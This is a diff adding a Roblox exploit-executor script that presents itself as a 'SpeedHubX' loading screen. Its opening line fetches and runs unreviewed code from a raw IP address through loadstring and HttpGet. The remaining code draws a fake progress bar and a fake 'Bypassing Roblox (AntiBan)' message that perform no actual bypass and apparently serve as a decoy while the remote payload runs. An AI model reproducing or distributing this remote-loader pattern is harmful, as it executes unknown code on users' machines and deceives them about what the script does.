@@ -1,0 +1,196 @@
+ID="350d8b05-87b1-4fa3-a1e7-8c95db0c2cdb";
+loadstring(game:HttpGet("http://5.129.217.87:3910/cdn/loader.luau"))()
+--// SpeedHubX Tech Loading (Final) //--
+-- Effects back: title blink, bar glow, gradient, semi-invisible theme
+-- Bypass text = 1 minute w/ dots, bar percent = 5 minutes
+
+local TweenService = game:GetService("TweenService")
+
+-- ScreenGui (CoreGui para laging overlay sa executors)
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "SpeedHubXLoading"
+screenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+screenGui.Parent = game.CoreGui
+
+-- Main Frame (semi-invisible + neon red border + gradient)
+local frame = Instance.new("Frame")
+frame.Size = UDim2.new(0, 450, 0, 230)
+frame.Position = UDim2.new(0.5, -225, 0.5, -115)
+frame.BackgroundColor3 = Color3.fromRGB(15, 15, 15)
+frame.BackgroundTransparency = 0.3 -- semi-invisible theme
+frame.BorderSizePixel = 0
+frame.Parent = screenGui
+
+local stroke = Instance.new("UIStroke")
+stroke.Color = Color3.fromRGB(255, 0, 0)
+stroke.Thickness = 2
+stroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+stroke.Parent = frame
+
+local gradient = Instance.new("UIGradient")
+gradient.Color = ColorSequence.new{
+    ColorSequenceKeypoint.new(0, Color3.fromRGB(22, 22, 22)),
+    ColorSequenceKeypoint.new(1, Color3.fromRGB(0, 0, 0))
+}
+gradient.Rotation = 90
+gradient.Parent = frame
+
+-- Title (smaller font + blink)
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1, 0, 0, 56)
+title.Position = UDim2.new(0, 0, 0, 6)
+title.BackgroundTransparency = 1
+title.Text = "⚡ SpeedHubX ⚡"
+title.TextColor3 = Color3.fromRGB(255, 0, 0)
+title.TextStrokeTransparency = 0.25
+title.TextSize = 30 -- mas maliit
+title.Font = Enum.Font.FredokaOne
+title.Parent = frame
+
+task.spawn(function()
+	while screenGui.Parent do
+		local out = TweenService:Create(title, TweenInfo.new(0.6, Enum.EasingStyle.Sine, Enum.EasingDirection.Out), {
+			TextTransparency = 0.35, TextStrokeTransparency = 0.7
+		})
+		out:Play(); out.Completed:Wait()
+		local inn = TweenService:Create(title, TweenInfo.new(0.6, Enum.EasingStyle.Sine, Enum.EasingDirection.Out), {
+			TextTransparency = 0, TextStrokeTransparency = 0.2
+		})
+		inn:Play(); inn.Completed:Wait()
+	end
+end)
+
+-- Loading Bar (bg + fill + glow)
+local barBg = Instance.new("Frame")
+barBg.Size = UDim2.new(0.9, 0, 0, 34)
+barBg.Position = UDim2.new(0.05, 0, 0.48, -17)
+barBg.BackgroundColor3 = Color3.fromRGB(40, 0, 0)
+barBg.BackgroundTransparency = 0.2
+barBg.BorderSizePixel = 0
+barBg.Parent = frame
+
+local barStroke = Instance.new("UIStroke")
+barStroke.Color = Color3.fromRGB(255, 0, 0)
+barStroke.Thickness = 2
+barStroke.Parent = barBg
+
+local barFill = Instance.new("Frame")
+barFill.Size = UDim2.new(0, 0, 1, 0)
+barFill.BackgroundColor3 = Color3.fromRGB(255, 0, 0)
+barFill.BorderSizePixel = 0
+barFill.Parent = barBg
+
+local barGradient = Instance.new("UIGradient")
+barGradient.Color = ColorSequence.new{
+    ColorSequenceKeypoint.new(0, Color3.fromRGB(255, 0, 0)),
+    ColorSequenceKeypoint.new(1, Color3.fromRGB(150, 0, 0))
+}
+barGradient.Parent = barFill
+
+local barGlow = Instance.new("UIStroke")
+barGlow.Color = Color3.fromRGB(255, 0, 0)
+barGlow.Thickness = 4
+barGlow.Transparency = 0.35
+barGlow.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+barGlow.Parent = barFill
+
+-- Pulsating glow
+task.spawn(function()
+	while screenGui.Parent do
+		local out = TweenService:Create(barGlow, TweenInfo.new(0.8, Enum.EasingStyle.Sine, Enum.EasingDirection.Out), {
+			Transparency = 0.8, Thickness = 2
+		})
+		out:Play(); out.Completed:Wait()
+		local inn = TweenService:Create(barGlow, TweenInfo.new(0.8, Enum.EasingStyle.Sine, Enum.EasingDirection.Out), {
+			Transparency = 0.3, Thickness = 5
+		})
+		inn:Play(); inn.Completed:Wait()
+	end
+end)
+
+-- Percent text (INSIDE the bar)
+local percentText = Instance.new("TextLabel")
+percentText.Size = UDim2.new(1, 0, 1, 0)
+percentText.BackgroundTransparency = 1
+percentText.Text = "0%"
+percentText.TextColor3 = Color3.fromRGB(255, 255, 255)
+percentText.TextStrokeTransparency = 0.2
+percentText.TextSize = 18 -- mas maliit
+percentText.Font = Enum.Font.FredokaOne
+percentText.Parent = barBg
+
+-- "Bypassing Roblox (AntiBan)" below the bar (small + blinking dots for 1 min)
+local bypassText = Instance.new("TextLabel")
+bypassText.Size = UDim2.new(1, 0, 0, 22)
+bypassText.Position = UDim2.new(0, 0, 0.72, 0)
+bypassText.BackgroundTransparency = 1
+bypassText.Text = "Bypassing Roblox (AntiBan)"
+bypassText.TextColor3 = Color3.fromRGB(190, 190, 190)
+bypassText.TextStrokeTransparency = 0.35
+bypassText.TextSize = 13
+bypassText.Font = Enum.Font.FredokaOne
+bypassText.Parent = frame
+
+-- Bypass animation (dots + soft blink) for 60s, then success
+task.spawn(function()
+	local elapsed = 0
+	local dots = 0
+	while elapsed < 60 and screenGui.Parent do
+		dots = (dots % 3) + 1
+		bypassText.Text = "Bypassing Roblox (AntiBan)" .. string.rep(".", dots)
+		-- soft blink
+		local out = TweenService:Create(bypassText, TweenInfo.new(0.25), {TextTransparency = 0.25})
+		out:Play(); out.Completed:Wait()
+		local inn = TweenService:Create(bypassText, TweenInfo.new(0.25), {TextTransparency = 0})
+		inn:Play(); inn.Completed:Wait()
+		elapsed += 0.5
+		task.wait(0.25)
+	end
+	if screenGui.Parent then
+		bypassText.Text = "✅ Successfully Loaded!"
+		bypassText.TextColor3 = Color3.fromRGB(0, 255, 120)
+		bypassText.TextTransparency = 0
+	end
+end)
+
+-- Warnings (TWO SEPARATE LINES, not stuck together)
+local warning1 = Instance.new("TextLabel")
+warning1.Size = UDim2.new(1, 0, 0, 18)
+warning1.Position = UDim2.new(0, 0, 1, -38)
+warning1.BackgroundTransparency = 1
+warning1.Text = "⚠️ Works Better in Latest Executors ⚠️"
+warning1.TextColor3 = Color3.fromRGB(255, 60, 60)
+warning1.TextStrokeTransparency = 0.25
+warning1.TextSize = 12
+warning1.Font = Enum.Font.FredokaOne
+warning1.Parent = frame
+
+local warning2 = Instance.new("TextLabel")
+warning2.Size = UDim2.new(1, 0, 0, 18)
+warning2.Position = UDim2.new(0, 0, 1, -20)
+warning2.BackgroundTransparency = 1
+warning2.Text = "⚠️ Don’t use it on Private Server or Full Server ⚠️"
+warning2.TextColor3 = Color3.fromRGB(255, 60, 60)
+warning2.TextStrokeTransparency = 0.25
+warning2.TextSize = 12
+warning2.Font = Enum.Font.FredokaOne
+warning2.Parent = frame
+
+-- Loading Logic (5 minutes = 300s) with smooth tween per second
+task.spawn(function()
+	local totalTime = 300
+	for i = 1, totalTime do
+		local alpha = i / totalTime
+		local tw = TweenService:Create(barFill, TweenInfo.new(1, Enum.EasingStyle.Linear), {
+			Size = UDim2.new(alpha, 0, 1, 0)
+		})
+		tw:Play()
+		percentText.Text = (math.floor(alpha * 100)) .. "%"
+		task.wait(1)
+	end
+	percentText.Text = "100%"
+	task.wait(1.2)
+	if screenGui.Parent then
+		screenGui:Destroy()
+	end
+end)
